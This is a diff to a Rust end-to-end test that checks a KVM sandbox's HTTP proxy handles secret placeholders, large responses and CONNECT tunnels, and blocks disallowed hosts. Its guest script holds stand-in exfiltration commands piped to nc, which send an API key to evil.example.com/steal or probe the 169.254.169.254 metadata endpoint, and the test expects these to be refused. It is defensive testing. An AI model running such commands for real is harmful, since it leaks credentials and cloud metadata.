@@ -1278,7 +1278,9 @@ async fn live_kvm_e2e_network_secret_placeholder_workspace_sync_and_checkpoint_s
                         Ok(0) => break,
                         Ok(n) => {
                             req_buf.extend_from_slice(&tmp[..n]);
-                            if req_buf.windows(4).any(|w| w == b"\r\n\r\n") {
+                            if req_buf.starts_with(b"PING-TUNNEL")
+                                || req_buf.windows(4).any(|w| w == b"\r\n\r\n")
+                            {
                                 break;
                             }
                         }
@@ -1286,8 +1288,17 @@ async fn live_kvm_e2e_network_secret_placeholder_workspace_sync_and_checkpoint_s
                     }
                 }
                 let req_text = String::from_utf8_lossy(&req_buf).into_owned();
+                if req_text.starts_with("PING-TUNNEL") {
+                    let _ = sock.write_all(b"PONG-TUNNEL\n").await;
+                    let _ = sock.shutdown().await;
+                    return;
+                }
                 seen.lock().await.push(req_text.clone());
-                let body = format!("upstream_seen={req_text}");
+                let body = if req_text.starts_with("GET /large ") || req_text.contains(" /large ") {
+                    "L".repeat(320 * 1024)
+                } else {
+                    format!("upstream_seen={req_text}")
+                };
                 let resp = format!(
                     "HTTP/1.1 200 OK\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
                     body.len()
@@ -1383,16 +1394,27 @@ async fn live_kvm_e2e_network_secret_placeholder_workspace_sync_and_checkpoint_s
         "set -eu\n\
          echo PROXY=$HTTP_PROXY\n\
          echo KEY=$OPENAI_API_KEY\n\
+         ip addr show lo | tr '\\n' ' '\n\
+         echo ''\n\
          cat /workspace/hello.txt\n\
          echo from-kvm-guest > /workspace/hello.txt\n\
          echo '===ALLOW==='\n\
          printf 'GET http://{upstream_addr}/v1/chat HTTP/1.1\\r\\nHost: {upstream_addr}\\r\\nAuthorization: Bearer %s\\r\\nConnection: close\\r\\n\\r\\n' \"$OPENAI_API_KEY\" | nc 127.0.0.1 3128\n\
          echo ''\n\
+         echo '===LARGE==='\n\
+         LARGE_LEN=$(printf 'GET http://{upstream_addr}/large HTTP/1.1\\r\\nHost: {upstream_addr}\\r\\nConnection: close\\r\\n\\r\\n' | nc 127.0.0.1 3128 | wc -c)\n\
+         echo LARGE_LEN=$LARGE_LEN\n\
+         echo '===CONNECT_ALLOW==='\n\
+         printf 'CONNECT {upstream_addr} HTTP/1.1\\r\\nHost: {upstream_addr}\\r\\n\\r\\nPING-TUNNEL\\n' | nc 127.0.0.1 3128\n\
+         echo ''\n\
+         echo '===CONNECT_DENY==='\n\
+         printf 'CONNECT evil.example.com:443 HTTP/1.1\\r\\nHost: evil.example.com:443\\r\\n\\r\\n' | nc 127.0.0.1 3128\n\
+         echo ''\n\
          echo '===UNLISTED==='\n\
          printf 'GET http://evil.example.com/steal HTTP/1.1\\r\\nHost: evil.example.com\\r\\nAuthorization: Bearer %s\\r\\nConnection: close\\r\\n\\r\\n' \"$OPENAI_API_KEY\" | nc 127.0.0.1 3128\n\
          echo ''\n\
          echo '===IMDS==='\n\
-         printf 'GET http://169.254.169.254/latest/meta-data/ HTTP/1.1\\r\\nHost: 169.254.169.254\\r\\nConnection: close\\r\\n\\r\\n' | nc 127.0.0.1 3128\n\
+         (printf 'POST http://169.254.169.254/latest/meta-data/ HTTP/1.1\\r\\nHost: 169.254.169.254\\r\\nContent-Length: 131072\\r\\nConnection: close\\r\\n\\r\\n'; dd if=/dev/zero bs=1024 count=128 2>/dev/null | tr '\\0' 'A') | nc 127.0.0.1 3128 || true\n\
          echo ''\n"
     );
     let mut stream = client
@@ -1430,6 +1452,10 @@ async fn live_kvm_e2e_network_secret_placeholder_workspace_sync_and_checkpoint_s
         stdout.contains(&format!("KEY={placeholder}")),
         "stdout: {stdout}"
     );
+    assert!(
+        stdout.contains("127.0.0.1/8") && stdout.contains("UP"),
+        "loopback lo not up: {stdout}"
+    );
     assert!(stdout.contains("from-host"), "stdout: {stdout}");
     assert!(
         !stdout.contains(real_secret),
@@ -1437,7 +1463,10 @@ async fn live_kvm_e2e_network_secret_placeholder_workspace_sync_and_checkpoint_s
     );
 
     let (_, after_allow) = stdout.split_once("===ALLOW===").unwrap();
-    let (allow_section, rest) = after_allow.split_once("===UNLISTED===").unwrap();
+    let (allow_section, rest) = after_allow.split_once("===LARGE===").unwrap();
+    let (large_section, rest) = rest.split_once("===CONNECT_ALLOW===").unwrap();
+    let (connect_allow_section, rest) = rest.split_once("===CONNECT_DENY===").unwrap();
+    let (connect_deny_section, rest) = rest.split_once("===UNLISTED===").unwrap();
     let (unlisted_section, imds_section) = rest.split_once("===IMDS===").unwrap();
     assert!(
         allow_section.contains("HTTP/1.1 200"),
@@ -1446,6 +1475,24 @@ async fn live_kvm_e2e_network_secret_placeholder_workspace_sync_and_checkpoint_s
     assert!(
         allow_section.contains(&format!("Bearer {placeholder}")),
         "scrubbed response missing placeholder: {allow_section}"
+    );
+    let large_len: usize = large_section
+        .lines()
+        .find_map(|l| l.strip_prefix("LARGE_LEN="))
+        .and_then(|v| v.trim().parse().ok())
+        .expect("missing LARGE_LEN");
+    assert!(
+        large_len > 320 * 1024,
+        "expected >320 KiB response through Port 1 credit replenishment, got {large_len}: {large_section}"
+    );
+    assert!(
+        connect_allow_section.contains("HTTP/1.1 200")
+            && connect_allow_section.contains("PONG-TUNNEL"),
+        "connect_allow_section: {connect_allow_section}"
+    );
+    assert!(
+        connect_deny_section.contains("HTTP/1.1 403"),
+        "connect_deny_section: {connect_deny_section}"
     );
     assert!(
         unlisted_section.contains("HTTP/1.1 403"),
@@ -1457,12 +1504,13 @@ async fn live_kvm_e2e_network_secret_placeholder_workspace_sync_and_checkpoint_s
     );
     {
         let seen = upstream_seen.lock().await;
-        assert_eq!(seen.len(), 1);
+        assert_eq!(seen.len(), 2);
         assert!(
             seen[0].contains(&format!("Bearer {real_secret}")),
             "upstream did not receive injected real secret: {}",
             seen[0]
         );
+        assert!(seen[1].contains("/large"));
     }
 
     // 3. Pull modified workspace from real guest and merge back to host directory.
@@ -1637,9 +1685,9 @@ async fn live_kvm_e2e_network_secret_placeholder_workspace_sync_and_checkpoint_s
     );
     {
         let seen = upstream_seen.lock().await;
-        assert_eq!(seen.len(), 3);
-        assert!(seen[2].contains("/post-rb"));
-        assert!(seen[2].contains(&format!("Bearer {real_secret}")));
+        assert_eq!(seen.len(), 4);
+        assert!(seen[3].contains("/post-rb"));
+        assert!(seen[3].contains(&format!("Bearer {real_secret}")));
     }
 
     // 6. Remove sandboxes and verify zero active proxies remain.
